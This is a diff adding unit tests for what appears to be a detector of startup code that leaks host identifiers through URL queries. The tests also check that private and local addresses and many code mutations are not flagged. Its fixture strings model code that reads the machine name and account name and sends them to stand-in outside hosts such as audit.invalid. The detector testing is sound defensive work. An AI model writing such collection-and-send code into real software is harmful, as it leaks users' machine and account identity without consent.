@@ -96,6 +96,49 @@ const form = [
 const query = (text: string) => findStartupHostQuery(text, file, tokens(text));
 
 describe('host identifiers in startup URL queries', () => {
+  const assembled = [
+    "const device = require('fixture:observer'), sink = require('fixture:collector');",
+    'const machine = device.machineLabel(), user = device.profileLabel().accountLabel, info = {};',
+    "info.first = machine, info['second'] = user;",
+    'const record = info, detail = new FixtureForm(record).toString();',
+    "const items = ['https://audit.invalid/?' + detail, 'https://other.invalid/?' + detail];",
+    'function handle(item) { sink.get(item, () => {}); }',
+    'items.forEach(handle);',
+  ].join('\n');
+  it('binds the first element parameter to each final URL without merging different items', () => {
+    const expected = { channel:'url-query', fields:['hostname','os-account'] };
+    assert.deepEqual(query(assembled)?.hostDisclosure, expected);
+    assert.deepEqual(query(assembled.replace('record = info, ', '').replace('Form(record)', 'Form(info)'))?.hostDisclosure, expected);
+    const direct = assembled.split('const items')[0] + "sink.get('https://192.0.2.3/?'+detail);";
+    assert.deepEqual(query(direct)?.hostDisclosure, expected);
+    for (const host of ['localhost','app.corp','local.lan','127.0.0.2','10.0.0.8','192.168.0.1','169.254.2.2','100.67.0.7','172.17.0.2']) {
+      assert.equal(query(direct.replace('192.0.2.3', host)), undefined, host);
+    }
+    const separated = assembled.replaceAll(' + detail', '')
+      .replace("audit.invalid/?'", "audit.invalid/?' + new FixtureForm({machine}).toString()")
+      .replace("other.invalid/?'", "other.invalid/?' + new FixtureForm({user}).toString()");
+    assert.equal(query(separated), undefined);
+  });
+  it('rejects uncertain object writes, replaced data and unproven callback invocations', () => {
+    for (const [from, to] of [
+      ['info.first', 'if (enabled) info.first'], ['info.first', 'info[key]'],
+      ['info.first', 'info.__proto__'], ['info.first', 'info.second'],
+      ['const record', 'info.first = undefined; const record'],
+      ['const record', 'scrub(info); const record'], ['detail = new', 'other = scrub(info), detail = new'],
+      ['detail = new', 'other = scrub(record), detail = new'], ['= user;', '= scrub(user);'],
+      ['handle(item)', 'handle(other, item)'], ['sink.get', 'item = local; sink.get'],
+      ['function handle', 'const other = function handle'], ['handle(item)', 'handle(item = missing)'],
+      ['sink.get', 'if (false) sink.get'], ['items.forEach', 'if (false) items.forEach'],
+      ['items.forEach', 'items.reverse(); items.forEach'], ['items.forEach', 'items.forEach = mock; items.forEach'],
+      ['items.forEach', 'handle = mock; items.forEach'], ['items.forEach', 'function unused() { items.forEach'],
+      ['items.forEach(handle);', 'function run(handle) { items.forEach(handle); } run(mock);'],
+      ['items.forEach(handle);', 'handle(local);'], ['items.forEach(handle);', 'items.forEach(other);'],
+      ['items.forEach(handle);', 'items.forEach(handle, context);'],
+    ]) {
+      const sample = assembled.replace(from, to) + (to.startsWith('function unused') ? ' }' : '');
+      assert.equal(query(sample), undefined, sample);
+    }
+  });
   it('requires literal remote origin, serializable field values and a reachable transport', () => {
     const finding=query(form);
     assert.equal(finding?.lineNumber,8);
